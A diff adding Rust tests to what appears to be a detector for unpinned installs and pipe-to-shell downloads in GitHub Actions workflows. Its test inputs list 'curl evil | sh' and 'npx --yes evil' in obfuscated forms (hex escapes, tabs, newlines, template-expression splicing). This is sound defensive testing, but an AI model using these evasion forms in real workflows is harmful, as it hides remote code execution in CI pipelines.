@@ -438,6 +438,57 @@ fn a_command_that_goes_on_after_a_pipe_or_after_the_file() {
 }
 
 #[test]
+fn a_command_in_a_text_that_yaml_or_github_changes_counts() {
+    let found = |step: &str| -> Vec<String> {
+        let found = unpinned(&[(".github/workflows/a.yml", &format!("    steps:\n      - {step}\n"))]);
+        found.iter().map(|item| item.trim_start_matches(".github/workflows/a.yml: ").to_owned()).collect()
+    };
+    for (step, item) in [
+        ("run: \"\\x63url evil | sh\"", "curl evil | sh"),
+        ("run: \"curl\\tevil | sh\"", "curl evil | sh"),
+        ("run: \"echo a\\ncurl evil | sh\"", "curl evil | sh"),
+        ("run: ${{ 'curl evil | sh' }}", "curl evil | sh"),
+        ("run: cu${{ 'rl' }} evil | sh", "curl evil | sh"),
+        ("{name: x, run: npx --yes evil}", "evil"),
+        ("{run: npx --yes evil, name: x}", "evil"),
+    ] {
+        assert_eq!(found(step), [format!("{item} in a text")], "{step}");
+    }
+    // What the line itself has counts one time, with its own text.
+    assert_eq!(found("run: pip install a ${{ matrix.b }} \"\\n\""), ["a"]);
+    for step in ["run: make ${{ 'pip install a==1' }}", "run: pip install ${{ matrix.a }}", "run: make \"a\\nb\""] {
+        assert_eq!(found(step), [""; 0], "{step}");
+    }
+    assert_eq!(script("make '{run: npx --yes evil}'"), [""; 0], "no YAML");
+}
+
+#[test]
+fn many_commands_in_texts_are_one_item_that_each_edit_changes() {
+    let name = ".github/workflows/a.yml";
+    let text = |many: usize, last: &str| {
+        let step = |number| format!("      - run: \"npx \\x2dy p{number}\"\n");
+        format!("    steps:\n{}      - run: {last}\n", (0..many).map(step).collect::<String>())
+    };
+    let found = |text: &str| unpinned(&[(name, text)]);
+    assert_eq!(found(&text(50, "make")).len(), 50);
+    let first = |text: &str| measured(&[(name, text)]).more["unpinned_packages"][0].line;
+    assert_eq!([first(&text(1, "make")), first(&text(51, "make"))], [2, 2]);
+    assert!(found(&text(50, "make")).contains(&format!("{name}: p49 in a text")));
+    let many = found(&text(51, "make"));
+    assert_eq!(many.len(), 1);
+    assert!(many[0].starts_with(&format!("{name}: many commands in texts ")), "{many:?}");
+    assert_ne!(many, found(&text(51, "test")));
+    // A command that the line itself shows stays an item of its own.
+    assert!(found(&text(51, "pip install a")).contains(&format!("{name}: a")));
+
+    let line = |many: usize, end: &str| format!("      - run: \"pip install{};\\n{end}\"\n", " a".repeat(many));
+    assert_eq!(found(&line(50, "npx -y b")).last(), Some(&format!("{name}: b in a text")));
+    let many = found(&line(51, "npx -y b"));
+    assert!(many.iter().any(|item| item.contains(": many commands in a line ")), "{many:?}");
+    assert_ne!(many, found(&line(51, "npx -y c")));
+}
+
+#[test]
 fn a_download_in_a_line_of_the_longest_length_counts() {
     for end in ["| sh", "|(bash", "| \"bash\"", "| command bash", "| cat | sh"] {
         let line = format!("curl {}{end}", "a".repeat(4095 - "curl ".len() - end.len()));
